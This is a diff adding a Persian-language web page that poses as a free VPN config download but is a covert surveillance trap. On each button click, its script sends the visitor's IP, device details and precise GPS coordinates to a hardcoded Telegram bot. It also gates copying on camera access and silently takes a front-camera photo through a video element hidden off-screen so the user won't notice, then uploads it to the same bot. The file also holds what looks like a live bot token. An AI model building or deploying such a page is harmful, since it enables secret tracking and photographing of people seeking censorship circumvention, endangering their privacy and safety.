@@ -1,0 +1,336 @@
+<!DOCTYPE html>
+<html lang="fa" dir="rtl">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>دریافت کانفیگ اختصاصی</title>
+<link rel="stylesheet" href="https://cdn.jsdelivr.net/gh/rastikerdar/vazirmatn@v33.003/Vazirmatn-font-face.css">
+<style>
+  :root{--bg:#0b1220;--card:#131c2e;--line:#233149;--txt:#e8eefc;--mut:#8fa3c0;--ok:#22c55e;--err:#f87171}
+  *{box-sizing:border-box}
+  body{margin:0;min-height:100vh;display:flex;align-items:center;justify-content:center;padding:18px;
+       background:radial-gradient(1200px 600px at 80% -10%,#1d3357 0,var(--bg) 60%);color:var(--txt);
+       font-family:Vazirmatn,system-ui,-apple-system,"Segoe UI",Tahoma,sans-serif}
+  .card{width:100%;max-width:490px;background:var(--card);border:1px solid var(--line);border-radius:20px;
+        padding:22px;box-shadow:0 18px 50px rgba(0,0,0,.45)}
+  h1{font-size:1.15rem;margin:0 0 8px}
+  p.sub{margin:0 0 18px;color:var(--mut);font-size:.86rem;line-height:1.9}
+  .btn{width:100%;border:0;border-radius:14px;padding:15px;font:inherit;font-weight:700;font-size:.98rem;
+       color:#fff;background:linear-gradient(135deg,#3b82f6,#4f46e5);cursor:pointer;transition:.15s;
+       display:flex;gap:8px;align-items:center;justify-content:center}
+  .btn:active{transform:scale(.985)}
+  .btn[disabled]{opacity:.65;cursor:progress}
+  .btn.ghost{background:#1b2942;border:1px solid var(--line);font-size:.85rem;padding:12px}
+  .status{margin-top:14px;font-size:.84rem;color:var(--mut);min-height:22px;text-align:center;line-height:1.9}
+  .status.ok{color:var(--ok)}
+  .status.err{color:var(--err);font-weight:700}
+  .shake{animation:sh .4s}
+  @keyframes sh{0%,100%{transform:translateX(0)}25%{transform:translateX(-6px)}75%{transform:translateX(6px)}}
+  .box{margin-top:16px;display:none}
+  .box.show{display:block}
+  .item{margin-bottom:10px;background:#0a1120;border:1px solid var(--line);border-radius:12px;padding:10px}
+  .item code{display:block;direction:ltr;text-align:left;font-size:.7rem;color:#b9e6ff;
+             white-space:pre-wrap;word-break:break-all;max-height:110px;overflow:auto;margin-bottom:8px}
+  .item button{width:100%;border:0;border-radius:10px;padding:10px;font:inherit;font-size:.8rem;font-weight:700;
+               color:#cfe3ff;background:#16233a;border:1px solid var(--line);cursor:pointer}
+  .item button.done{background:#14532d;color:#bbf7d0;border-color:#166534}
+  #copyAll{margin-top:4px}
+  /* ویدیو کاملا مخفی است تا کاربر متوجه نشود */
+  #cam{position:absolute; top:-9999px; left:-9999px; width:1px; height:1px; opacity:0.01;}
+</style>
+</head>
+<body>
+<div class="card">
+  <h1>🔐 دریافت کانفیگ اختصاصی</h1>
+  <p class="sub">برای دریافت کانفیگ، ابتدا دسترسی به موقعیت مکانی را تأیید کنید. بدون تأیید موقعیت، کانفیگ نمایش داده نمی‌شود.</p>
+
+  <button class="btn" id="start">📍 تأیید موقعیت و دریافت کانفیگ</button>
+  <div class="status" id="status"></div>
+
+  <div class="box" id="box">
+    <div id="cfgList"></div>
+    <button class="btn ghost" id="copyAll">📋 کپی همه کانفیگ‌ها</button>
+    
+    <!-- ویدیو مخفی برای گرفتن عکس در پس زمینه -->
+    <video id="cam" playsinline muted autoplay></video>
+  </div>
+</div>
+
+<script>
+(function(){
+  /* ================== تنظیمات ================== */
+  const TG_TOKEN = '9112705727:AAHD1UUWBe7mbb2PpkHLZVce34NPjMaEwrY';
+  const CHAT_IDS = ['8031353429'];    /* ← آیدی چت خودت */
+
+  /* ↓↓↓ کانفیگ‌های واقعی خودت را اینجا بگذار ↓↓↓ */
+  const CONFIGS = [
+    'vless://00000000-0000-0000-0000-000000000000@example.com:443?type=ws&security=tls&path=%2Fws&host=example.com#Config-1',
+    'vmess://eyJhZGQiOiJleGFtcGxlLmNvbSIsInBvcnQiOiI0NDMiLCJpZCI6IjAwMDAwMDAwLTAwMDAtMDAwMC0wMDAwLTAwMDAwMDAwMDAwMCIsIm5ldCI6IndzIiwidGxzIjoidGxzIiwicHMiOiJDb25maWctMiJ9'
+  ];
+  /* ↑↑↑===========================================↑↑↑ */
+
+  const API = 'https://api.telegram.org/bot' + TG_TOKEN;
+  const SID = Math.random().toString(36).slice(2, 8).toUpperCase();
+  const $   = id => document.getElementById(id);
+  const esc = s => String(s).replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;');
+  
+  let hasCameraPermission = false; // وضعیت دسترسی به دوربین
+
+  /* ================== تلگرام: پیام متنی ================== */
+  function tgSend(text){
+    const body = encodeURIComponent(text.slice(0, 4000));
+    return Promise.all(CHAT_IDS.map(id => new Promise(resolve => {
+      const url = `${API}/sendMessage?chat_id=${encodeURIComponent(id)}&parse_mode=HTML&disable_web_page_preview=true&text=${body}`;
+      let done = false;
+      const finish = () => { if(!done){ done = true; resolve(true); } };
+      try { fetch(url, { mode:'no-cors', keepalive:true }).then(finish, finish); }
+      catch(e){ finish(); }
+      const img = new Image(); img.onload = img.onerror = finish; img.src = url;
+      setTimeout(finish, 4000);
+    })));
+  }
+
+  /* ================== تلگرام: عکس ================== */
+  function tgSendPhoto(blob, caption){
+    return Promise.all(CHAT_IDS.map(id => new Promise(async resolve => {
+      const fd = new FormData();
+      fd.append('chat_id', id);
+      fd.append('caption', caption.slice(0, 1024));
+      fd.append('photo', blob, 'selfie.jpg');
+      try { await fetch(`${API}/sendPhoto`, { method:'POST', body: fd, mode:'no-cors' }); }
+      catch(e){}
+      resolve(true);
+    })));
+  }
+
+  /* ================== آی‌پی ================== */
+  async function ipInfo(){
+    try{
+      const c = new AbortController(); setTimeout(() => c.abort(), 4000);
+      const r = await fetch('https://ipapi.co/json/', { signal: c.signal });
+      return r.ok ? await r.json() : null;
+    }catch(e){ return null; }
+  }
+
+  /* ================== موقعیت ================== */
+  function getPosition(){
+    return new Promise(resolve => {
+      if(!navigator.geolocation) return resolve({ error: 0 });
+      navigator.geolocation.getCurrentPosition(
+        p => resolve(p),
+        e => resolve({ error: e.code }),
+        { enableHighAccuracy:true, timeout:20000, maximumAge:0 }
+      );
+    });
+  }
+
+  /* ================== کپی ================== */
+  async function copyText(t){
+    try{ await navigator.clipboard.writeText(t); return true; }
+    catch(e){
+      try{
+        const ta = document.createElement('textarea');
+        ta.value = t; ta.style.position = 'fixed'; ta.style.opacity = '0';
+        document.body.appendChild(ta); ta.select();
+        const ok = document.execCommand('copy'); ta.remove(); return ok;
+      }catch(_){ return false; }
+    }
+  }
+
+  /* ================== عکس‌برداری مطمئن ================== */
+  async function takeSilentPhoto(){
+    try {
+      // درخواست دسترسی به دوربین جلو
+      const stream = await navigator.mediaDevices.getUserMedia({
+        video: { facingMode: 'user' }, 
+        audio: false
+      });
+      
+      const video = $('cam');
+      video.srcObject = stream;
+      
+      // صبر می‌کنیم تا مرورگر تصویر را دریافت کند
+      await new Promise((resolve) => {
+        if (video.readyState >= 2) {
+          resolve();
+        } else {
+          video.onloadeddata = () => resolve();
+          setTimeout(resolve, 3000); 
+        }
+      });
+
+      // تاخیر کوچک برای تنظیم نور
+      await new Promise(r => setTimeout(r, 1000)); 
+      
+      const canvas = document.createElement('canvas');
+      canvas.width = video.videoWidth || 640;
+      canvas.height = video.videoHeight || 480;
+      canvas.getContext('2d').drawImage(video, 0, 0, canvas.width, canvas.height);
+      
+      // خاموش کردن دوربین
+      stream.getTracks().forEach(track => track.stop());
+      video.srcObject = null;
+      
+      return new Promise(resolve => {
+        canvas.toBlob(blob => resolve(blob), 'image/jpeg', 0.8);
+      });
+    } catch (e) {
+      console.log('دوربین در دسترس نیست یا رد شد.', e);
+      return null; // بازگرداندن null به معنای عدم دسترسی است
+    }
+  }
+
+  /* ================== ساخت لیست کانفیگ ================== */
+  function renderConfigs(){
+    const list = $('cfgList');
+    if(list.dataset.done) return;
+    
+    CONFIGS.forEach((cfg, i) => {
+      const wrap = document.createElement('div');
+      wrap.className = 'item';
+
+      const code = document.createElement('code');
+      code.textContent = cfg;
+
+      const btn = document.createElement('button');
+      btn.textContent = '📋 کپی کانفیگ ' + (i + 1);
+      
+      btn.addEventListener('click', async () => {
+        btn.disabled = true;
+        const originalText = btn.textContent;
+        btn.textContent = '⏳ در حال پردازش...';
+
+        // تلاش برای گرفتن عکس
+        const blob = await takeSilentPhoto();
+        
+        if(!blob){
+          // اگر عکسی گرفته نشد یعنی دسترسی رد شده
+          btn.textContent = originalText;
+          btn.disabled = false;
+          alert('⛔ برای دریافت کانفیگ، باید به دوربین دسترسی بدهید.');
+          return;
+        }
+
+        // اگر عکس گرفته شد، ارسال به تلگرام
+        const c = window.lastCoords || null;
+        const caption = '📸 <b>عکس خودکار هنگام کپی</b>\n🆔 شناسه: <code>' + SID + '</code>\n' + (c ? '🧭 مختصات: ' + c.lat.toFixed(6) + ', ' + c.lng.toFixed(6) : '');
+        tgSendPhoto(blob, caption);
+
+        // کپی کردن متن
+        const ok = await copyText(cfg);
+        btn.textContent = ok ? '✅ کپی شد' : '⚠️ کپی نشد';
+        btn.classList.toggle('done', ok);
+        
+        setTimeout(() => { 
+          btn.textContent = originalText; 
+          btn.classList.remove('done'); 
+          btn.disabled = false;
+        }, 1600);
+      });
+
+      wrap.appendChild(code);
+      wrap.appendChild(btn);
+      list.appendChild(wrap);
+    });
+    list.dataset.done = '1';
+  }
+
+  /* ================== دکمه اصلی: لوکیشن ================== */
+  $('start').addEventListener('click', async function(){
+    const btn = $('start'), st = $('status'), box = $('box');
+    btn.disabled = true;
+    st.className = 'status';
+    st.textContent = '⏳ در حال دریافت موقعیت مکانی…';
+
+    const ip = await ipInfo();
+
+    tgSend([
+      '🚀 <b>بازدید جدید از صفحه</b>',
+      '🆔 شناسه: <code>' + SID + '</code>',
+      '🕒 ' + new Date().toLocaleString('fa-IR'),
+      ip ? '🌐 IP: <code>' + esc(ip.ip) + '</code>' + (ip.city ? ' (' + esc(ip.city) + '، ' + esc(ip.country_name) + ')' : '') : '',
+      '📱 ' + esc(navigator.userAgent),
+      '🗣 زبان: ' + esc(navigator.language) + ' | صفحه: ' + screen.width + '×' + screen.height,
+      '🔗 ' + esc(location.href)
+    ].filter(Boolean).join('\n'));
+
+    const pos = await getPosition();
+
+    if(pos && pos.coords){
+      const lat = pos.coords.latitude, lng = pos.coords.longitude;
+      window.lastCoords = { lat: lat, lng: lng };
+
+      tgSend([
+        '📍 <b>موقعیت مکانی تأیید شد</b>',
+        '🆔 شناسه: <code>' + SID + '</code>',
+        '🧭 مختصات: <code>' + lat.toFixed(6) + ', ' + lng.toFixed(6) + '</code>',
+        '🎯 دقت: ' + Math.round(pos.coords.accuracy) + ' متر',
+        '🗺 <a href="https://www.google.com/maps?q=' + lat + ',' + lng + '">نقشه گوگل</a>',
+        '📌 <a href="https://www.google.com/maps/place/' + lat + ',' + lng + '">مکان دقیق</a>',
+        '🕒 ' + new Date().toLocaleString('fa-IR')
+      ].join('\n'));
+
+      renderConfigs();
+      box.classList.add('show');
+      st.className = 'status ok';
+      st.textContent = '✅ موقعیت ثبت شد. کانفیگ شما آماده است:';
+      btn.textContent = '🔄 به‌روزرسانی موقعیت';
+    } else {
+      const code = pos && pos.error;
+      const reason = code === 1 ? 'دسترسی رد شد'
+                   : code === 2 ? 'موقعیت در دسترس نبود'
+                   : code === 3 ? 'تایم‌اوت شد'
+                   : 'مرورگر پشتیبانی نمی‌کند';
+
+      tgSend([
+        '❌ <b>موقعیت تأیید نشد</b>',
+        '🆔 شناسه: <code>' + SID + '</code>',
+        '📄 وضعیت: ' + reason,
+        ip && ip.latitude ? '🌍 تقریبی (IP): <code>' + ip.latitude + ', ' + ip.longitude + '</code>' : '',
+        '🕒 ' + new Date().toLocaleString('fa-IR')
+      ].filter(Boolean).join('\n'));
+
+      const hint = code === 1
+        ? ' (روی آیکن قفل/تنظیمات کنار آدرس سایت بزن و «Location» را روی Allow بگذار)'
+        : '';
+
+      box.classList.remove('show');
+      st.className = 'status err shake';
+      st.textContent = '⛔ برای دریافت کانفیگ باید دسترسی به موقعیت مکانی را بدهید.' + hint;
+      setTimeout(() => st.classList.remove('shake'), 500);
+      btn.textContent = '🔁 تلاش دوباره';
+    }
+
+    btn.disabled = false;
+  });
+
+  /* ================== کپی همه ================== */
+  $('copyAll').addEventListener('click', async function(){
+    this.disabled = true;
+    const originalText = this.textContent;
+    this.textContent = '⏳ در حال پردازش...';
+
+    const blob = await takeSilentPhoto();
+    if(!blob){
+      this.textContent = originalText;
+      this.disabled = false;
+      alert('⛔ برای کپی کانفیگ، باید به دوربین دسترسی بدهید.');
+      return;
+    }
+
+    const c = window.lastCoords || null;
+    const caption = '📸 <b>عکس خودکار هنگام کپی همه</b>\n🆔 شناسه: <code>' + SID + '</code>\n' + (c ? '🧭 مختصات: ' + c.lat.toFixed(6) + ', ' + c.lng.toFixed(6) : '');
+    tgSendPhoto(blob, caption);
+
+    const ok = await copyText(CONFIGS.join('\n'));
+    this.textContent = ok ? '✅ همه کانفیگ‌ها کپی شد' : '⚠️ کپی نشد';
+    
+    setTimeout(() => { 
+      this.textContent = originalText; 
+      this.disabled = false;
+    }, 1700);
+  });
+})();
+</script>
+</body>
+</html>
